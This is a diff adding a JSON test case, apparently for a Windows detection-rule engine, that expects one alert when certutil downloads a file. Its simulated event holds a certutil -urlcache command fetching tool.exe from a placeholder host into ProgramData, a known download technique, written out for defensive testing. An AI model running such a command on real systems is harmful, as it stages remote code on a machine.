@@ -1,0 +1,34 @@
+{
+  "id": "SC102",
+  "title": "certutil downloads a program",
+  "track": "rule",
+  "expected_detection_source": "rule",
+  "rule_id": "rule.windows_tool_downloads_file",
+  "description": "Positive: certutil.exe brings a program from an address and saves it under ProgramData. rule.windows_tool_downloads_file matches, and exactly one alert is emitted with final_score 0.6; no other rule of the 69 fires. Run in CI by rules_ac_003 against the whole rule set.",
+  "input": {
+    "cges_events": [
+      {
+        "activity_id": 1,
+        "process_name": "cmd.exe",
+        "image_file_name": "C:\\Windows\\System32\\cmd.exe",
+        "process_pid": 9204,
+        "process_parent_pid": 1030
+      },
+      {
+        "activity_id": 1,
+        "process_name": "certutil.exe",
+        "image_file_name": "C:\\Windows\\System32\\certutil.exe",
+        "process_pid": 9205,
+        "process_parent_pid": 9204,
+        "process_command_line": "certutil -urlcache -split -f https://files.example/tool.exe C:\\ProgramData\\tool.exe"
+      }
+    ]
+  },
+  "expected": {
+    "alert": true,
+    "alert_count": 1,
+    "rule_id": "rule.windows_tool_downloads_file",
+    "detection_source": "rule",
+    "final_score": 0.6
+  }
+}
